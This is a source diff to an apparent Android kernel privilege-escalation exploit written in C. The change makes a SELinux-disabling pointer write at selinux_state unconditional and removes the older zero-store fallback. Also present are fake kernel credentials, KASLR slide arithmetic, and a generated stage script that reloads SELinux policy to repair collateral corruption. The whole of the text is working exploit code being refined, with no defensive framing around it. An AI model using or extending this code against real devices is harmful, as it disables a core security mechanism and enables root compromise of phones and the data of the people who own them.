@@ -3392,12 +3392,12 @@ static void write_ksu_script(void)
      * permissive (the stage script carries the fake cred's domain). */
     fputs("\necho \"[stage] worker uid=$(id -u) euid=$(id -ru) "
           "ctx=$(cat /proc/self/attr/current 2>&1)\"\n", out);
-    if (getenv("TIMER_SELINUX_PTR"))
     {
-        /* Option 1 repairs: checkreqprot and policycap[] are overwritten by
-         * the pointer value's other bytes; reload the live policy (which
-         * re-derives policycap[] via security_load_policycaps) and reset the
-         * cached checkreqprot. Same two steps as GhostLock's W1 fixup. */
+        /* SELinux pointer-write repairs: checkreqprot and policycap[] are
+         * overwritten by the pointer value's other bytes; reload the live
+         * policy (which re-derives policycap[] via security_load_policycaps)
+         * and reset the cached checkreqprot. Same two steps as GhostLock's W1
+         * fixup. */
         fputs(
             "\necho 0 > /sys/fs/selinux/checkreqprot 2>/dev/null\n"
             "TPOL=/data/local/tmp/.timer_selinux_policy\n"
@@ -4718,7 +4718,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
         }
         else if (mode == 3)
         {
-            /* Pointer-valued write (option 1): the stored word must zero the
+            /* Pointer-valued SELinux write: the stored word must zero the
              * enforcing byte (byte 0 = 0), keep the initialized byte's bit 0
              * set, and give the erase a mapped parent whose child slot can
              * take the collateral.
@@ -6039,9 +6039,8 @@ int main(int argc, char **argv)
         return 0;
     }
     logf("[+] build %s\n", release);
-    if (getenv("TIMER_SELINUX_PTR"))
-        logf("[+] selinux ptr experiment on (enforce@%u init@%u)\n",
-             g_selinux_enforcing_off, g_selinux_initialized_off);
+    logf("[+] selinux write: pointer at selinux_state (enforce@%u init@%u)\n",
+         g_selinux_enforcing_off, g_selinux_initialized_off);
     if (tuning_path)
         tuning_load(tuning_path);
 
@@ -6185,12 +6184,12 @@ int main(int argc, char **argv)
         fake_cred_a = fc.A;
         logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
              SELINUX_STATE_STATIC + g_slide);
-        if (getenv("TIMER_SELINUX_PTR"))
         {
-            /* Option 1: an 8-byte pointer store AT selinux_state (enforcing
-             * byte 0), not a zero store starting 7 bytes before it. The value
-             * clears enforcing, keeps initialized's bit 0 set, and is repaired
-             * (checkreqprot + policycap) by the stage script's policy reload. */
+            /* An 8-byte pointer store AT selinux_state.enforcing (not a zero
+             * store starting 7 bytes before the struct, which corrupted the
+             * preceding symbol on 5.15.194). The value clears enforcing, keeps
+             * initialized's bit 0 set, and its other bytes (checkreqprot,
+             * policycap[]) are repaired by the stage script's policy reload. */
             const unsigned long long base =
                 SELINUX_STATE_STATIC + g_slide;
             const unsigned long long st =
@@ -6218,23 +6217,6 @@ int main(int argc, char **argv)
             }
             if (!sel_ok)
                 park_forever("selinux ptr write failed");
-        }
-        else
-        {
-            int sel_ok = 0;
-
-            for (int a = 0; a < 3 && !sel_ok; a++)
-            {
-                if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
-                                "selinux", raw, NULL))
-                    break;
-                sel_ok = read_enforce() == 0;
-                if (!sel_ok)
-                    logf("[!] selinux still enforcing after the write; "
-                         "replanting\n");
-            }
-            if (!sel_ok)
-                park_forever("selinux write failed");
         }
         if (read_panic_on_warn() != 0)
         {
